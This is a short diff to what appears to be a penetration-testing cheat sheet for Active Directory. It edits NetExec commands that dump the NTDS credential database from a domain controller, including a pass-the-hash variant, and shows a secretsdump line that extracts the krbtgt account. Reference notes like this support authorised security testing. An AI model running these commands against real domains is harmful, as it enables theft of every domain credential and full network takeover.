@@ -115,8 +115,8 @@ impacket-secretsdump $DOMAIN/$USER:$PASS@$DC_IP -just-dc-user krbtgt
 ```bash
 # Netexec
 nxc smb $DC_IP -u $USER -p $PASS --ntds
-nxc smb $DC_IP -u $USER -p $PASS --ntds vss
-
+nxc smb $DC_IP -u $USER -p $PASS --ntds vss 
+# If timeout --smb-timeout 100
 nxc smb $DC_IP -u $USER -H $HASH --ntds
 ```
 
